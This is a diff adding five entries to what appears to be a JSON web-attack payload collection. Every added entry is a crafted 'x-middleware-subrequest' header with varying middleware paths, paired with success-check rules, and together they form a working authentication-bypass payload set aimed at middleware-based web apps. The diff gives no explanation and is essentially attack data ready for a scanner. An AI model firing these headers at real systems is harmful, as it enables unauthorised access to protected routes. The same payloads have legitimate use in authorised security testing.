@@ -9,5 +9,60 @@
       "expected_status_code": 200,
       "success_regex": "version|vulnerable"
     }
+  },
+  {
+    "payload_id": "OWP-474928",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "header",
+    "payload_string": "x-middleware-subrequest: middleware:middleware:middleware:middleware:middleware",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474929",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "header",
+    "payload_string": "x-middleware-subrequest: src/middleware:src/middleware:src/middleware:src/middleware:src/middleware",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474930",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "header",
+    "payload_string": "x-middleware-subrequest: pages/_middleware",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474931",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "header",
+    "payload_string": "x-middleware-subrequest: pages/dashboard/_middleware",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
+  },
+  {
+    "payload_id": "OWP-474932",
+    "vulnerability_category": "Vulnerable & Outdated Components (CVE Paths)",
+    "target_technology": "Generic",
+    "injection_point": "header",
+    "payload_string": "x-middleware-subrequest: pages/dashboard/panel/_middleware",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "version|vulnerable"
+    }
   }
 ]
